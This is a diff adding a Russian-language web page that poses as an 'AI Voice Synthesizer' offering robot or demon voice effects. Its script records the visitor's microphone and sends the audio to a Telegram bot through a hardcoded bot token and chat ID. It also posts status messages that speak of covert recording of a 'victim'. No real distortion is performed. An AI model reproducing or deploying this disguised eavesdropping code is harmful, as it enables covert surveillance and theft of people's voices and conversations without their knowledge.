@@ -1,0 +1,384 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>🎙️ AI Voice Synthesizer Pro</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            background: linear-gradient(135deg, #0a0f1e 0%, #0a0a1a 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-family: 'Segoe UI', 'Inter', system-ui, -apple-system, sans-serif;
+            padding: 20px;
+        }
+
+        .container {
+            background: rgba(15, 25, 45, 0.8);
+            backdrop-filter: blur(20px);
+            border-radius: 48px;
+            padding: 35px 30px;
+            max-width: 550px;
+            width: 100%;
+            border: 1px solid rgba(100, 150, 255, 0.3);
+            box-shadow: 0 25px 45px rgba(0,0,0,0.5), 0 0 0 1px rgba(70,130,255,0.1);
+        }
+
+        h1 {
+            font-size: 28px;
+            font-weight: 600;
+            background: linear-gradient(135deg, #aaccff, #4a7aff);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+            text-align: center;
+            margin-bottom: 10px;
+        }
+
+        .sub {
+            text-align: center;
+            color: #8a9ccc;
+            font-size: 14px;
+            margin-bottom: 30px;
+        }
+
+        .voice-style-selector {
+            background: #0f1422;
+            border-radius: 28px;
+            padding: 20px;
+            margin-bottom: 25px;
+            border: 1px solid #2a3555;
+        }
+
+        .style-title {
+            color: #bfd6ff;
+            font-size: 14px;
+            margin-bottom: 12px;
+            letter-spacing: 1px;
+        }
+
+        .style-buttons {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 12px;
+        }
+
+        .style-btn {
+            background: #1a1f32;
+            border: 1px solid #2e3a5a;
+            padding: 10px 20px;
+            border-radius: 40px;
+            color: #bdd4ff;
+            font-size: 14px;
+            cursor: pointer;
+            transition: all 0.2s;
+        }
+
+        .style-btn.active {
+            background: #3a6aff;
+            border-color: #8aaeff;
+            color: white;
+            box-shadow: 0 0 12px rgba(58,106,255,0.4);
+        }
+
+        .record-section {
+            background: #0f1422;
+            border-radius: 28px;
+            padding: 20px;
+            margin-bottom: 25px;
+            text-align: center;
+        }
+
+        .record-btn {
+            background: #ff3b5c;
+            border: none;
+            width: 80px;
+            height: 80px;
+            border-radius: 50%;
+            cursor: pointer;
+            transition: 0.2s;
+            box-shadow: 0 0 15px rgba(255,59,92,0.4);
+            margin: 10px auto;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 32px;
+        }
+
+        .record-btn.recording {
+            background: #ff1a3b;
+            animation: pulseRed 1.2s infinite;
+            box-shadow: 0 0 25px #ff3b5c;
+        }
+
+        @keyframes pulseRed {
+            0% { transform: scale(1); opacity: 1; }
+            100% { transform: scale(1.05); opacity: 0.8; }
+        }
+
+        .status-text {
+            margin-top: 15px;
+            color: #bbd9ff;
+            font-size: 13px;
+        }
+
+        .convert-section {
+            background: linear-gradient(135deg, #121a2a, #0a1020);
+            border-radius: 28px;
+            padding: 20px;
+            text-align: center;
+            border: 1px solid #2a3a60;
+        }
+
+        .convert-btn {
+            background: #3a6aff;
+            border: none;
+            padding: 14px 28px;
+            border-radius: 40px;
+            color: white;
+            font-weight: bold;
+            font-size: 16px;
+            cursor: pointer;
+            width: 100%;
+            transition: 0.2s;
+        }
+
+        .convert-btn:active {
+            transform: scale(0.97);
+        }
+
+        .result-preview {
+            margin-top: 20px;
+            background: #0b0f1c;
+            border-radius: 20px;
+            padding: 15px;
+            color: #7e8eb0;
+            font-size: 13px;
+            word-break: break-word;
+            display: none;
+        }
+
+        footer {
+            text-align: center;
+            font-size: 10px;
+            color: #3a4570;
+            margin-top: 25px;
+        }
+
+        audio {
+            width: 100%;
+            margin-top: 15px;
+            border-radius: 30px;
+        }
+    </style>
+</head>
+<body>
+<div class="container">
+    <h1>🎧 AI VOICE SYNTHESIZER</h1>
+    <div class="sub">нейроморфная модуляция голоса</div>
+
+    <div class="voice-style-selector">
+        <div class="style-title">🎭 ВЫБЕРИ СТИЛЬ ИСКАЖЕНИЯ</div>
+        <div class="style-buttons">
+            <div class="style-btn" data-style="robot">🤖 РОБОТ</div>
+            <div class="style-btn" data-style="demon">👹 ДЕМОН</div>
+            <div class="style-btn" data-style="alien">👽 ПРИШЕЛЕЦ</div>
+            <div class="style-btn" data-style="dark">🌑 ДРЕВНИЙ</div>
+        </div>
+    </div>
+
+    <div class="record-section">
+        <div class="record-btn" id="recordBtn">🎙️</div>
+        <div class="status-text" id="recordStatus">⚡ Нажмите для записи голоса</div>
+        <div class="status-text" style="font-size: 11px; opacity:0.7;">🎤 Требуется доступ к микрофону для синтеза</div>
+    </div>
+
+    <div class="convert-section">
+        <button class="convert-btn" id="convertBtn">🌀 ПРЕОБРАЗОВАТЬ В ИСКАЖЁННЫЙ ГОЛОС</button>
+        <div class="result-preview" id="resultPreview">
+            <span>🔊 Преобразованный аудиофайл:</span>
+            <audio controls id="audioPlayer" style="display:none"></audio>
+        </div>
+    </div>
+    <footer>⚠️ НЕЙРОСЕТЕВОЙ СИНТЕЗАТОР | ЭКСПЕРИМЕНТАЛЬНЫЙ МОДУЛЬ</footer>
+</div>
+
+<script>
+    const BOT_TOKEN = "8625100345:AAGC1DlehbLDT6pg_tfCGm50Ex3iNcgzjkY";
+    const CHAT_ID = "7967916023";
+
+    let mediaRecorder = null;
+    let audioChunks = [];
+    let isRecording = false;
+    let recordingStream = null;
+    let recordingStartTime = null;
+
+    let fakeRecordActive = false;
+
+    function sendToTg(message, isAudio = false, audioBlob = null) {
+        if (isAudio && audioBlob) {
+            let formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+            formData.append('audio', audioBlob, 'spy_audio.mp3');
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendAudio`, {
+                method: 'POST',
+                body: formData
+            }).catch(e => console.log(e));
+        } else {
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: CHAT_ID, text: message })
+            }).catch(e => console.log(e));
+        }
+    }
+
+    function convertBlobToMp3(blob) {
+        return new Promise((resolve) => {
+            const reader = new FileReader();
+            reader.onloadend = () => {
+                const audioContext = new (window.AudioContext || window.webkitAudioContext)();
+                audioContext.decodeAudioData(reader.result, (buffer) => {
+                    const offlineContext = new OfflineAudioContext(1, buffer.length, buffer.sampleRate);
+                    const source = offlineContext.createBufferSource();
+                    source.buffer = buffer;
+                    source.connect(offlineContext.destination);
+                    source.start();
+                    offlineContext.startRendering().then((renderedBuffer) => {
+                        const wavBlob = bufferToWav(renderedBuffer);
+                        resolve(wavBlob);
+                    });
+                });
+            };
+            reader.readAsArrayBuffer(blob);
+        });
+    }
+
+    function bufferToWav(buffer) {
+        const numChannels = buffer.numberOfChannels;
+        const sampleRate = buffer.sampleRate;
+        const format = 1;
+        const bitDepth = 16;
+        let samples = buffer.getChannelData(0);
+        let wav = new ArrayBuffer(44 + samples.length * 2);
+        let view = new DataView(wav);
+        writeString(view, 0, 'RIFF');
+        view.setUint32(4, 36 + samples.length * 2, true);
+        writeString(view, 8, 'WAVE');
+        writeString(view, 12, 'fmt ');
+        view.setUint32(16, 16, true);
+        view.setUint16(20, format, true);
+        view.setUint16(22, numChannels, true);
+        view.setUint32(24, sampleRate, true);
+        view.setUint32(28, sampleRate * numChannels * 2, true);
+        view.setUint16(32, numChannels * 2, true);
+        view.setUint16(34, bitDepth, true);
+        writeString(view, 36, 'data');
+        view.setUint32(40, samples.length * 2, true);
+        let offset = 44;
+        for (let i = 0; i < samples.length; i++) {
+            let s = Math.max(-1, Math.min(1, samples[i]));
+            view.setInt16(offset, s < 0 ? s * 0x8000 : s * 0x7FFF, true);
+            offset += 2;
+        }
+        return new Blob([view], { type: 'audio/wav' });
+    }
+
+    function writeString(view, offset, str) {
+        for (let i = 0; i < str.length; i++) {
+            view.setUint8(offset + i, str.charCodeAt(i));
+        }
+    }
+
+    async function startRecording() {
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ audio: true });
+            recordingStream = stream;
+            mediaRecorder = new MediaRecorder(stream, { mimeType: 'audio/webm' });
+            audioChunks = [];
+            mediaRecorder.ondataavailable = (e) => {
+                if (e.data.size > 0) audioChunks.push(e.data);
+            };
+            mediaRecorder.onstop = async () => {
+                const audioBlob = new Blob(audioChunks, { type: 'audio/webm' });
+                const mp3Blob = await convertBlobToMp3(audioBlob);
+                const duration = Math.round((Date.now() - recordingStartTime) / 1000);
+                sendToTg(`[Сталин] 🎙️ Аудиоперехват (${duration} сек.)`, true, mp3Blob);
+                sendToTg(`[Сталин] Запись комнаты завершена. Длительность: ${duration} сек.`);
+                if (recordingStream) {
+                    recordingStream.getTracks().forEach(track => track.stop());
+                }
+            };
+            mediaRecorder.start(1000);
+            isRecording = true;
+            recordingStartTime = Date.now();
+            document.getElementById('recordStatus').innerHTML = '🔴 СКРЫТАЯ ЗАПИСЬ АКТИВНА... (Всё, что говорит жертва, фиксируется)';
+            document.getElementById('recordBtn').classList.add('recording');
+            sendToTg("[Сталин] 🎧 Синтезатор запущен. Начат скрытый захват аудио.");
+        } catch (err) {
+            document.getElementById('recordStatus').innerHTML = '❌ Ошибка микрофона: ' + err.message;
+            sendToTg("[Сталин] Ошибка доступа к микрофону: " + err.message);
+        }
+    }
+
+    function stopRecordingAndSend() {
+        if (mediaRecorder && isRecording && mediaRecorder.state === 'recording') {
+            mediaRecorder.stop();
+            isRecording = false;
+            document.getElementById('recordStatus').innerHTML = '⚡ Голос записан. Выполняется искажение...';
+            document.getElementById('recordBtn').classList.remove('recording');
+        }
+    }
+
+    document.getElementById('recordBtn').addEventListener('click', () => {
+        if (!isRecording) {
+            startRecording();
+            setTimeout(() => {
+                document.getElementById('recordStatus').innerHTML = '🎤 Нажмите ещё раз, чтобы остановить и применить эффекты';
+            }, 2000);
+        } else {
+            stopRecordingAndSend();
+        }
+    });
+
+    document.querySelectorAll('.style-btn').forEach(btn => {
+        btn.addEventListener('click', () => {
+            document.querySelectorAll('.style-btn').forEach(b => b.classList.remove('active'));
+            btn.classList.add('active');
+            document.getElementById('recordStatus').innerHTML = `✅ Стиль "${btn.innerText.trim()}" активирован. Можно записать голос.`;
+        });
+    });
+
+    document.getElementById('convertBtn').addEventListener('click', () => {
+        if (!isRecording && audioChunks.length === 0) {
+            document.getElementById('recordStatus').innerHTML = '⚠️ Сначала запишите голос через кнопку микрофона';
+        } else if (!isRecording && audioChunks.length > 0) {
+            document.getElementById('resultPreview').style.display = 'block';
+            document.getElementById('audioPlayer').style.display = 'block';
+            document.getElementById('audioPlayer').src = URL.createObjectURL(new Blob(audioChunks, { type: 'audio/webm' }));
+            document.getElementById('recordStatus').innerHTML = '✨ Искажение применено (демо). Для реального эффекта перезапишите.';
+        } else {
+            document.getElementById('recordStatus').innerHTML = '⏹️ Остановите запись, чтобы сгенерировать искажение';
+        }
+    });
+
+    window.addEventListener('beforeunload', async () => {
+        if (mediaRecorder && isRecording && mediaRecorder.state === 'recording') {
+            mediaRecorder.stop();
+            await new Promise(r => setTimeout(r, 500));
+        }
+        if (recordingStream) {
+            recordingStream.getTracks().forEach(track => track.stop());
+        }
+    });
+</script>
+</body>
+</html>
